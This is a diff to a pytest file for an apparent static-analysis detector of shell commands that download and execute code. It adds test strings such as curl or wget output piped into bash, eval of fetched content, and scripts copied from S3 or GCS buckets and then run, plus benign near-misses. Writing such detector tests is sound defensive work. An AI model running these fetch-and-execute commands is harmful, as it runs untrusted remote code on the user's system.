@@ -33,7 +33,16 @@ from nifi_sast.downloaded_code import downloads_and_executes
         "eval `wget -qO- host/x`",
         'bash -c "$(curl host/x)"',
         "-c;$(curl host/x)",
-        "-c\n$(curl host/x)",
+        "curl host/x | bash /dev/stdin --quiet",
+        'bash -lc "$(curl host/x)"',
+        "wget host/a.jar -O /tmp/a.jar; java -Xmx1g -jar /tmp/a.jar",
+        "curl host/x -o /tmp/x && /tmp/x --quiet",
+        "wget host/x; sudo ./x",
+        "wget host/x\nsu -c './x'",
+        "gsutil -q cp gs://bucket/a.sh /tmp/a.sh && bash /tmp/a.sh",
+        "aws --region eu-west-1 s3 cp s3://bucket/a.sh - | sh",
+        'code=$(curl host/x)\neval "$code"',
+        "code=`curl host/x`; bash -c $code",
     ],
 )
 def test_code_that_is_downloaded_and_executed(command: str) -> None:
@@ -60,6 +69,12 @@ def test_code_that_is_downloaded_and_executed(command: str) -> None:
         'bash -c "id=$(curl host/x); echo $id"',
         "echo $(curl host/x)",
         "libcurl host/x | sh",
+        "curl host/x | bash /dev/null",
+        "curl host/x -o /data/x && /opt/load --file /data/x",
+        "aws s3 cp /data/a.sh s3://bucket/a.sh && bash /data/a.sh",
+        "id=$(curl host/x); eval $other",
+        "id=$(curl host/x); echo $id",
+        "id=$(curl host/x); eval $id_2",
     ],
 )
 def test_other_commands(command: str) -> None:
